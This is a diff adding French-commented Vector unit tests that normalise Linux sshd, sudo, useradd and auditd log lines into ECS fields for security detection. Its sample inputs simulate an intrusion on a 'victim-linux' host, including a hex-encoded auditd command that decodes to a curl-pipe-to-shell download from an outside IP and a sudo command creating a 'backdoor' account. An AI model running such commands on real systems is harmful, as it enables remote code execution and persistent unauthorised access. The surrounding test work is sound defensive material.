@@ -1,0 +1,304 @@
+# Tests unitaires de la normalisation Linux -> ECS.
+# Lancement : ./scripts/test_vector.ps1  (ou `vector test` dans le conteneur)
+tests:
+
+  # ------------------------------------------------------------------ sshd ---
+  - name: "sshd : mot de passe refusé pour un utilisateur inexistant"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sshd-session
+          hostname: victim-linux
+          facility: auth
+          severity: info
+          procid: 1234
+          message: "Failed password for invalid user admin from 172.30.0.10 port 50122 ssh2"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.module, "system")
+              assert_eq!(.event.dataset, "system.auth")
+              assert_eq!(.event.category, ["authentication"])
+              assert_eq!(.event.action, "ssh_login")
+              assert_eq!(.event.outcome, "failure")
+              assert_eq!(.user.name, "admin")
+              assert_eq!(.source.ip, "172.30.0.10")
+              assert_eq!(.source.port, 50122)
+              assert_eq!(.system.auth.ssh.invalid_user, true)
+              assert_eq!(.host.name, "victim-linux")
+              assert_eq!(.process.pid, 1234)
+
+  - name: "sshd : connexion réussie par mot de passe"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sshd
+          hostname: victim-linux
+          facility: auth
+          severity: info
+          message: "Accepted password for alice from 172.30.0.10 port 50200 ssh2"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.outcome, "success")
+              assert_eq!(.user.name, "alice")
+              assert_eq!(.system.auth.ssh.method, "password")
+              assert_eq!(.system.auth.ssh.invalid_user, false)
+              assert_eq!(.related.ip, ["172.30.0.10"])
+
+  - name: "sshd : utilisateur invalide"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sshd-session
+          hostname: victim-linux
+          facility: auth
+          severity: info
+          message: "Invalid user oracle from 172.30.0.10 port 50300"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.action, "ssh_invalid_user")
+              assert_eq!(.event.outcome, "failure")
+              assert_eq!(.user.name, "oracle")
+
+  - name: "NÉGATIF : message sshd sans authentification -> pas de catégorie"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sshd
+          hostname: victim-linux
+          facility: auth
+          severity: info
+          message: "Server listening on 0.0.0.0 port 22."
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.dataset, "system.auth")
+              assert!(!exists(.event.category))
+              assert!(!exists(.event.outcome))
+              assert!(!exists(.source.ip))
+
+  - name: "NÉGATIF : message cron ordinaire -> system.syslog"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: CRON
+          hostname: victim-linux
+          facility: cron
+          severity: info
+          message: "(root) CMD (test -x /usr/sbin/anacron)"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.dataset, "system.syslog")
+              assert_eq!(.process.name, "CRON")
+              assert!(!exists(.event.action))
+
+  # ------------------------------------------------------------------ sudo ---
+  - name: "sudo : commande exécutée en root"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sudo
+          hostname: victim-linux
+          facility: authpriv
+          severity: notice
+          message: "   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/sbin/useradd -m backdoor"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.action, "sudo_command")
+              assert_eq!(.event.outcome, "success")
+              assert_eq!(.user.name, "alice")
+              assert_eq!(.user.effective.name, "root")
+              assert_eq!(.system.auth.sudo.command, "/usr/sbin/useradd -m backdoor")
+
+  - name: "sudo : commande sans terminal (pas de champ TTY, format réel Debian 13)"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sudo
+          hostname: victim-linux
+          facility: authpriv
+          severity: notice
+          message: "alice : PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/id"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.action, "sudo_command")
+              assert_eq!(.user.name, "alice")
+              assert_eq!(.system.auth.sudo.command, "/usr/bin/id")
+              assert!(!exists(.system.auth.sudo.tty))
+
+  - name: "sudo : refus (utilisateur hors sudoers)"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: sudo
+          hostname: victim-linux
+          facility: authpriv
+          severity: alert
+          message: "bob : user NOT in sudoers ; TTY=pts/1 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/bash"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.outcome, "failure")
+              assert_eq!(.system.auth.sudo.error, "user NOT in sudoers")
+
+  # ----------------------------------------------------- gestion des comptes ---
+  - name: "useradd : création de compte"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: useradd
+          hostname: victim-linux
+          facility: authpriv
+          severity: info
+          message: "new user: name=backdoor, UID=1001, GID=1001, home=/home/backdoor, shell=/bin/sh, from=/dev/pts/0"
+    outputs:
+      - extract_from: linux_parse
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.category, ["iam"])
+              assert_eq!(.event.type, ["user", "creation"])
+              assert_eq!(.user.target.name, "backdoor")
+              assert_eq!(.user.target.id, "1001")
+
+  # ----------------------------------------------------------------- auditd ---
+  - name: "auditd : SYSCALL + EXECVE (hex) + CWD regroupés en un événement process"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: audit-log
+          hostname: victim-linux
+          facility: local6
+          severity: info
+          message: 'type=SYSCALL msg=audit(1765700000.123:777): arch=c000003e syscall=59 success=yes exit=0 ppid=2481 pid=2510 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts1 ses=5 comm="bash" exe="/usr/bin/bash" subj=unconfined key="exec_user"'
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: audit-log
+          hostname: victim-linux
+          facility: local6
+          severity: info
+          message: 'type=EXECVE msg=audit(1765700000.123:777): argc=3 a0="bash" a1="-c" a2=6375726C202D7320687474703A2F2F3139382E35312E3130302E32332F782E7368207C207368'
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: audit-log
+          hostname: victim-linux
+          facility: local6
+          severity: info
+          message: 'type=CWD msg=audit(1765700000.123:777): cwd="/tmp"'
+    outputs:
+      - extract_from: auditd_ecs
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.module, "auditd")
+              assert_eq!(.event.category, ["process"])
+              assert_eq!(.event.action, "executed")
+              assert_eq!(.process.executable, "/usr/bin/bash")
+              assert_eq!(.process.args, ["bash", "-c", "curl -s http://198.51.100.23/x.sh | sh"])
+              assert_eq!(.process.command_line, "bash -c curl -s http://198.51.100.23/x.sh | sh")
+              assert_eq!(.process.working_directory, "/tmp")
+              assert_eq!(.process.pid, 2510)
+              assert_eq!(.user.audit.id, "1000")
+              assert_eq!(.tags, ["exec_user"])
+              # flat_unique (reduce) ne garantit pas l'ordre : on vérifie le contenu
+              types = array!(.auditd.log.record_type)
+              assert_eq!(length(types), 3)
+              assert!(includes(types, "SYSCALL") && includes(types, "EXECVE") && includes(types, "CWD"))
+              assert_eq!(to_unix_timestamp(timestamp!(."@timestamp"), unit: "milliseconds"), 1765700000123)
+              assert!(!exists(.audit_seq))
+              assert!(!exists(.audit_syscall))
+
+  - name: "auditd : échec PAM depuis une IP externe"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: audit-log
+          hostname: victim-linux
+          facility: local6
+          severity: info
+          message: "type=USER_AUTH msg=audit(1765700001.000:778): pid=2700 uid=0 auid=4294967295 ses=4294967295 subj=unconfined msg='op=PAM:authentication grantors=? acct=\"alice\" exe=\"/usr/sbin/sshd\" hostname=203.0.113.50 addr=203.0.113.50 terminal=ssh res=failed'"
+    outputs:
+      - extract_from: auditd_ecs
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.category, ["authentication"])
+              assert_eq!(.event.outcome, "failure")
+              assert_eq!(.user.name, "alice")
+              assert_eq!(.source.ip, "203.0.113.50")
+              assert_eq!(.process.name, "sshd")
+              assert!(!exists(.user.audit.id))
+
+  - name: "auditd : USER_CMD de sudo avec commande hexadécimale"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: audit-log
+          hostname: victim-linux
+          facility: local6
+          severity: info
+          message: "type=USER_CMD msg=audit(1765700002.000:779): pid=2600 uid=1000 auid=1000 ses=5 subj=unconfined msg='cwd=\"/home/alice\" cmd=75736572616464202D6D206261636B646F6F72 exe=\"/usr/bin/sudo\" terminal=pts/1 res=success'"
+    outputs:
+      - extract_from: auditd_ecs
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.action, "ran-command")
+              assert_eq!(.process.command_line, "useradd -m backdoor")
+              assert_eq!(.process.working_directory, "/home/alice")
+
+  - name: "auditd : ADD_USER -> iam, compte cible"
+    inputs:
+      - insert_at: linux_parse
+        type: log
+        log_fields:
+          appname: audit-log
+          hostname: victim-linux
+          facility: local6
+          severity: info
+          message: "type=ADD_USER msg=audit(1765700003.000:780): pid=2601 uid=0 auid=1000 ses=5 subj=unconfined msg='op=adding-user acct=\"backdoor\" exe=\"/usr/sbin/useradd\" hostname=victim-linux addr=? terminal=pts/1 res=success'"
+    outputs:
+      - extract_from: auditd_ecs
+        conditions:
+          - type: vrl
+            source: |
+              assert_eq!(.event.category, ["iam"])
+              assert_eq!(.event.type, ["user", "creation"])
+              assert_eq!(.user.target.name, "backdoor")
+              assert!(!exists(.user.name))
+              assert!(!exists(.source.ip))
